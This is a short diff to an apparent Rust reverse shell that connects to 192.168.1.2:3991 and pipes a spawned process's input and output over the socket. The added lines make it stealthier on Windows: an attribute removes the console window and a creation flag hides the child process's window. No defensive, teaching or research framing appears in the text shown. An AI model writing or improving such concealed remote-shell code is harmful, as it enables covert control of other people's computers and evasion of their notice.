@@ -1,7 +1,10 @@
+#![windows_subsystem = "windows"]
 use std::io::{self, Read, Write};
 use std::net::TcpStream;
 use std::process::{Command, Stdio};
 use std::thread;
+
+use std::os::windows::process::CommandExt;
 
 fn main() {
     let addr = "192.168.1.2:3991";
@@ -11,6 +14,7 @@ fn main() {
             .stdin(Stdio::piped())
             .stdout(Stdio::piped())
             .stderr(Stdio::piped())
+            .creation_flags(0x08000000)
             .spawn()
             .expect("Error");
 
